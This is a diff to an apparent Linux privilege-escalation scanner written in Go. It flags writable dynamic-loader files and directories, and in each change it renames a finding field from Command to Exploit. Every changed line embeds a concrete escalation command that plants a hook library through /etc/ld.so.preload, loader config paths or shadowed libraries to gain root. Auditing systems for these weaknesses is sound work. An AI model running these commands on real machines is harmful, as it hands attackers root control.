@@ -31,7 +31,7 @@ func scan(t probe.Target) (bool, string) {
 	// /etc/ld.so.preload: the loader injects these into every process.
 	if perm, exists, _ := t.StatFile(preloadFile); exists {
 		if finding, writable := t.Writable(perm, preloadEffect); writable {
-			finding.Command = buildHook + "; echo /tmp/hook.so >> " + preloadFile + "   # next sudo/su/cron runs it as root"
+			finding.Exploit = buildHook + "; echo /tmp/hook.so >> " + preloadFile + "   # next sudo/su/cron runs it as root"
 			findings = append(findings, finding)
 		}
 		findings = append(findings, libraryFindings(t)...)
@@ -65,7 +65,7 @@ func ldConfigFindings(t probe.Target) []probe.Finding {
 		if perm, ok, _ := t.StatFile(cf); ok {
 			if f, writable := t.Writable(perm,
 				"is a dynamic-loader config; append a directory you control to the library search path"); writable {
-				f.Command = "echo /tmp/evil >> " + cf + "; mkdir -p /tmp/evil; " + buildHook + "; cp /tmp/hook.so /tmp/evil/   # then: ldconfig (root runs it, or it runs on boot)"
+				f.Exploit = "echo /tmp/evil >> " + cf + "; mkdir -p /tmp/evil; " + buildHook + "; cp /tmp/hook.so /tmp/evil/   # then: ldconfig (root runs it, or it runs on boot)"
 				findings = append(findings, f)
 			}
 		}
@@ -85,7 +85,7 @@ func ldConfigFindings(t probe.Target) []probe.Finding {
 				continue
 			}
 			if f, writable := t.Writable(dirPerm, ldConfigEffect); writable {
-				f.Command = buildHook + "; cp /tmp/hook.so " + dir + "/   # shadow a library linked by a root process"
+				f.Exploit = buildHook + "; cp /tmp/hook.so " + dir + "/   # shadow a library linked by a root process"
 				findings = append(findings, f)
 			}
 		}
@@ -132,7 +132,7 @@ func libraryFindings(t probe.Target) []probe.Finding {
 		if exists {
 			if finding, writable := t.Writable(perm,
 				"is preloaded by "+preloadFile+", so replacing it runs code with the victim's privileges"); writable {
-				finding.Command = "cp /tmp/hook.so " + entry + "   # replace the preloaded library"
+				finding.Exploit = "cp /tmp/hook.so " + entry + "   # replace the preloaded library"
 				findings = append(findings, finding)
 				continue
 			}
@@ -147,7 +147,7 @@ func libraryFindings(t probe.Target) []probe.Finding {
 		}
 		if finding, writable := t.Writable(dirPerm,
 			"holds the preloaded library "+entry+", which can be added or replaced"); writable {
-			finding.Command = buildHook + "; cp /tmp/hook.so " + entry
+			finding.Exploit = buildHook + "; cp /tmp/hook.so " + entry
 			findings = append(findings, finding)
 		}
 	}
